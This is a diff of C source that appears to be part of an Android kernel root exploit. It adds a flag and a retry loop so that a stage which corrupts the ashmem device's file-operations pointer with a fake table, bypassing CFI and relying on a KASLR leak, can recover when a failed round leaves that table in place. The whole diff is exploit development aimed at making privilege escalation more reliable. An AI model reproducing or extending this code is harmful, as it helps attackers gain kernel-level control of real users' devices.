@@ -15,6 +15,8 @@ int pipe_stage_attempts;
 int cfi_dirty_seen;
 int cfi_last_step;
 int cfi_last_errno;
+/* set when open(/dev/ashmem) failed ENXIO (fake_fops installed, KASLR wrong) */
+int cfi_open_failed;
 int kaslr_done;
 int kaslr_step;
 uint64_t kaslr_fops_alias;
@@ -159,6 +161,7 @@ int install_child_root(int fd) {
 int try_cfi_stage(void) {
   pr_debug("Attempting CFI stage\n");
   cfi_attempts++;
+  cfi_open_failed = 0;
 
   int fd = open_ashmem_device();
   pr_debug("device opened for CFI stage\n");
@@ -171,15 +174,28 @@ int try_cfi_stage(void) {
   if (fd < 0) {
     cfi_last_step = 11;
     cfi_last_errno = errno;
-    pr_warning("Failed to open ashmem device (errno=%d); a leftover "
-               "fake_fops from a failed round breaks misc_open - "
-               "restoring and retrying\n", errno);
-    request_fops_restore();
-    usleep(100 * 1000);
-    fd = open_ashmem_device();
+    /*
+     * open(/dev/ashmem) fails with ENXIO when ASHMEM_MISC_FOPS still
+     * points at a fake table whose open pointer is broken (misc_open
+     * calls fops->open). The 32-bit restore is probabilistic (its
+     * "chain complete" does not guarantee the write landed), so retry
+     * the restore a few times before giving up on this round.
+     */
+    pr_warning("Failed to open ashmem device (errno=%d); leftover fake_fops "
+               "breaks misc_open - restoring and retrying\n", errno);
+    cfi_open_failed = 1;
+    for (int attempt = 0; attempt < 4; attempt++) {
+      request_fops_restore();
+      usleep(100 * 1000);
+      fd = open_ashmem_device();
+      if (fd >= 0) {
+        break;
+      }
+      pr_warning("open ashmem retry %d/4 failed errno=%d\n",
+                 attempt + 1, errno);
+    }
     if (fd < 0) {
       cfi_last_errno = errno;
-      pr_warning("open ashmem retry failed (errno=%d)\n", errno);
       return 0;
     }
   }
